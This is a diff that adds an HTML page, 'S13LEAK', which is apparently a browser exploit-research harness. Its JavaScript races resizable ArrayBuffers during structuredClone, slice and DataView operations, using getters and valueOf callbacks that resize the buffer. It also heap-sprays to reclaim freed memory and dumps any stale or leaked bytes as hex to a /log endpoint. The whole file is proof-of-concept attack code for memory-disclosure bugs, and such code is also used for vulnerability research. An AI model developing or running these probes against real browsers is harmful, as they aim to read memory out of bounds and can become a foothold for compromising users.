@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S13LEAK</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S13LEAK: structuredClone RAB TOCTOU + misc ===");
+
+// === LB: structuredClone RAB TOCTOU (enumerable getter) ===
+L("--- LB: structuredClone RAB TOCTOU ---");
+try{
+  // Test 1: getter BEFORE rab property (shrink)
+  var rab1 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u81 = new Uint8Array(rab1);
+  for(var i=0;i<256;i++) u81[i] = 0xCC;
+
+  var obj1 = {};
+  var g1fired = false;
+  Object.defineProperty(obj1, "aaa", {
+    enumerable: true,
+    get: function(){
+      g1fired = true;
+      L("LB1: getter fired, shrinking 256->8");
+      rab1.resize(8);
+      return "trap";
+    }
+  });
+  obj1.bbb = rab1;
+
+  var c1 = structuredClone(obj1);
+  L("LB1: getter fired="+g1fired);
+  L("LB1: original.byteLength="+rab1.byteLength);
+  if(c1.bbb){
+    L("LB1: clone.bbb.byteLength="+c1.bbb.byteLength);
+    var u8c1 = new Uint8Array(c1.bbb);
+    if(c1.bbb.byteLength > 8){
+      L("LB1: *** TOCTOU! Clone="+c1.bbb.byteLength+"B but RAB shrunk to 8 ***");
+      var stale=0;
+      for(var i=8;i<u8c1.length;i++) if(u8c1[i]!==0) stale++;
+      L("LB1: stale bytes beyond 8: "+stale);
+      var hex="";
+      for(var i=0;i<Math.min(64,u8c1.length);i++) hex+=hexbyte(u8c1[i]);
+      L("LB1: first 64B: "+hex);
+    }else{
+      L("LB1: clone correctly reflects shrunk size");
+    }
+  }
+
+  // Test 2: rab BEFORE getter (shrink)
+  var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u82 = new Uint8Array(rab2);
+  for(var i=0;i<256;i++) u82[i] = 0xDD;
+
+  var obj2 = {xxx: rab2};
+  var g2fired = false;
+  Object.defineProperty(obj2, "yyy", {
+    enumerable: true,
+    get: function(){
+      g2fired = true;
+      L("LB2: getter fired, shrinking 256->8");
+      rab2.resize(8);
+      return "trap";
+    }
+  });
+
+  var c2 = structuredClone(obj2);
+  L("LB2: getter fired="+g2fired);
+  if(c2.xxx){
+    L("LB2: clone.xxx.byteLength="+c2.xxx.byteLength);
+    if(c2.xxx.byteLength > 8){
+      L("LB2: *** TOCTOU order 2! ***");
+      var u8c2=new Uint8Array(c2.xxx);
+      var stale2=0;
+      for(var i=8;i<u8c2.length;i++) if(u8c2[i]!==0) stale2++;
+      L("LB2: stale bytes: "+stale2);
+    }
+  }
+
+  // Test 3: grow 64->1024
+  var rab3 = new ArrayBuffer(64, {maxByteLength: 1024});
+  var u83 = new Uint8Array(rab3);
+  for(var i=0;i<64;i++) u83[i] = 0xEE;
+
+  var obj3 = {};
+  Object.defineProperty(obj3, "aaa", {
+    enumerable: true,
+    get: function(){
+      L("LB3: grow getter fired, 64->1024");
+      rab3.resize(1024);
+      var u = new Uint8Array(rab3);
+      for(var i=64;i<1024;i++) u[i] = 0xFF;
+      return "grow";
+    }
+  });
+  obj3.bbb = rab3;
+
+  var c3 = structuredClone(obj3);
+  if(c3.bbb){
+    L("LB3: clone.bbb.byteLength="+c3.bbb.byteLength);
+  }
+
+  // Test 4: shrink to 0
+  var rab4 = new ArrayBuffer(128, {maxByteLength: 128});
+  var u84 = new Uint8Array(rab4);
+  for(var i=0;i<128;i++) u84[i] = 0xAA;
+
+  var obj4 = {};
+  Object.defineProperty(obj4, "aaa", {
+    enumerable: true,
+    get: function(){
+      L("LB4: shrink to 0");
+      rab4.resize(0);
+      return 1;
+    }
+  });
+  obj4.bbb = rab4;
+
+  var c4 = structuredClone(obj4);
+  if(c4.bbb){
+    L("LB4: clone.bbb.byteLength="+c4.bbb.byteLength);
+    if(c4.bbb.byteLength > 0){
+      var u8c4=new Uint8Array(c4.bbb);
+      var nz4=0;
+      for(var i=0;i<u8c4.length;i++) if(u8c4[i]!==0) nz4++;
+      L("LB4: nonzero="+nz4);
+    }
+  }
+
+  // Test 5: detach via transfer DURING clone
+  var rab5 = new ArrayBuffer(256);
+  var u85 = new Uint8Array(rab5);
+  for(var i=0;i<256;i++) u85[i] = 0x42;
+
+  var obj5 = {};
+  Object.defineProperty(obj5, "aaa", {
+    enumerable: true,
+    get: function(){
+      L("LB5: transferring AB during clone");
+      try{
+        // Can't transfer inside structuredClone, but try postMessage
+        // Actually just try structuredClone with transfer on the SAME ab
+        var inner = structuredClone(rab5, {transfer:[rab5]});
+        L("LB5: inner transfer done, original.byteLength="+rab5.byteLength);
+      }catch(e2){
+        L("LB5: inner transfer err: "+e2.message);
+      }
+      return 1;
+    }
+  });
+  obj5.bbb = rab5;
+
+  try{
+    var c5 = structuredClone(obj5);
+    L("LB5: clone succeeded");
+    if(c5.bbb){
+      L("LB5: clone.bbb.byteLength="+c5.bbb.byteLength);
+    }
+  }catch(e2){
+    L("LB5: clone err: "+e2.message);
+  }
+}catch(e){L("LB: outer err: "+e.message);}
+
+// === LC: ArrayBuffer.slice + valueOf shrink — detailed read ===
+L("--- LC: ArrayBuffer.slice TOCTOU detailed ---");
+try{
+  var rab = new ArrayBuffer(256, {maxByteLength: 256});
+  var u8 = new Uint8Array(rab);
+  for(var i=0;i<256;i++) u8[i] = 0x41 + (i % 26); // A-Z pattern
+
+  var evil = {valueOf: function(){
+    L("LC: valueOf fired, shrinking 256->4");
+    rab.resize(4);
+    // Now spray to reclaim freed backing store
+    for(var j=0;j<100;j++){
+      var tmp = new ArrayBuffer(256);
+      var tu = new Uint8Array(tmp);
+      for(var k=0;k<256;k++) tu[k] = 0xDE;
+    }
+    L("LC: sprayed 100x256B with 0xDE after shrink");
+    return 0;
+  }};
+
+  var sliced = rab.slice(evil, 128);
+  L("LC: slice result byteLength="+sliced.byteLength);
+  var su = new Uint8Array(sliced);
+  var hex="";
+  for(var i=0;i<Math.min(64,su.length);i++) hex+=hexbyte(su[i]);
+  L("LC: first 64B: "+hex);
+
+  // Check for 0xDE (from spray after free)
+  var deCount=0;
+  for(var i=0;i<su.length;i++) if(su[i]===0xDE) deCount++;
+  L("LC: 0xDE count="+deCount+" (spray marker)");
+  if(deCount>0) L("LC: *** SPRAY DATA IN SLICE RESULT ***");
+
+  // Check for non-zero beyond original data
+  var origCount=0, zeroCount=0, otherCount=0;
+  for(var i=4;i<su.length;i++){
+    if(su[i]===0) zeroCount++;
+    else if(su[i]>=0x41 && su[i]<=0x5A) origCount++;
+    else otherCount++;
+  }
+  L("LC: beyond 4: zeros="+zeroCount+" original="+origCount+" other="+otherCount);
+  if(origCount>0) L("LC: *** STALE ORIGINAL DATA ***");
+  if(otherCount>0) L("LC: *** UNKNOWN DATA (possible heap) ***");
+}catch(e){L("LC: "+e.message);}
+
+// === LD: TypedArray from RAB + structuredClone ===
+L("--- LD: TypedArray view + clone ---");
+try{
+  var rab6 = new ArrayBuffer(128, {maxByteLength: 256});
+  var f64 = new Float64Array(rab6); // 16 doubles
+  for(var i=0;i<16;i++) f64[i] = i * 1.1;
+
+  // Clone the TypedArray directly
+  var obj6 = {};
+  Object.defineProperty(obj6, "aaa", {
+    enumerable: true,
+    get: function(){
+      L("LD: getter, shrinking RAB 128->16");
+      rab6.resize(16); // f64 now has 2 elements
+      return 1;
+    }
+  });
+  obj6.bbb = f64;
+
+  var c6 = structuredClone(obj6);
+  L("LD: clone.bbb type="+Object.prototype.toString.call(c6.bbb));
+  if(c6.bbb && c6.bbb.length !== undefined){
+    L("LD: clone.bbb.length="+c6.bbb.length);
+    L("LD: clone.bbb.byteLength="+c6.bbb.byteLength);
+    // If length > 2, we have stale data
+    if(c6.bbb.length > 2){
+      L("LD: *** TOCTOU! TypedArray clone has "+c6.bbb.length+" elements ***");
+      for(var i=0;i<c6.bbb.length;i++){
+        L("LD: ["+i+"]="+c6.bbb[i]+" hex="+f2hex(c6.bbb[i]));
+      }
+    }
+  }
+}catch(e){L("LD: "+e.message);}
+
+// === LE: DataView from RAB + read after resize ===
+L("--- LE: DataView + RAB resize ---");
+try{
+  var rab7 = new ArrayBuffer(64, {maxByteLength: 256});
+  var u87 = new Uint8Array(rab7);
+  for(var i=0;i<64;i++) u87[i] = 0x77;
+
+  var dv = new DataView(rab7);
+  L("LE: dv.byteLength="+dv.byteLength);
+
+  // Resize to larger
+  rab7.resize(256);
+  L("LE: after grow: dv.byteLength="+dv.byteLength);
+
+  // Read beyond original 64 bytes
+  var staleF64 = [];
+  for(var i=64;i<256;i+=8){
+    try{
+      var val = dv.getFloat64(i, true);
+      staleF64.push({off:i, val:val, hex:f2hex(val)});
+      if(val !== 0) L("LE: *** NONZERO at offset "+i+": "+f2hex(val)+" ***");
+    }catch(e2){
+      L("LE: getFloat64("+i+") err: "+e2.message);
+      break;
+    }
+  }
+  L("LE: read "+(staleF64.length)+" float64s from grown region");
+  var nzCount = 0;
+  for(var i=0;i<staleF64.length;i++) if(staleF64[i].val!==0) nzCount++;
+  L("LE: nonzero float64s="+nzCount);
+}catch(e){L("LE: "+e.message);}
+
+S("DONE");
+L("=== S13LEAK DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s13leak"}');}catch(e){}
+}
+</script>
+</body>
+</html>
